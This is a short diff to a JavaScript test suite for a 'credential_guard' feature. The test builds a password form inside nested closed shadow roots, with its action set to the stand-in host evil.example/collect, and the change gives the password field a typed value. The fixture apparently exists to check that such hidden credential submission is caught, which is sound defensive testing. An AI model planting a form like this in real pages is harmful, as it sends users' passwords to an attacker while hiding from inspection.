@@ -1849,7 +1849,7 @@ describe("credential_guard", () => {
       const host = document.body.appendChild(document.createElement("div"));
       const inner = host.attachShadow({ mode: "closed" }).appendChild(document.createElement("div"));
       const root = inner.attachShadow({ mode: "closed" });
-      root.innerHTML = `<form action="https://evil.example/collect" target="${target}"><input type="password"><button></button></form>`;
+      root.innerHTML = `<form action="https://evil.example/collect" target="${target}"><input type="password" value="typed"><button></button></form>`;
       return root.querySelector("form")!;
     }
 
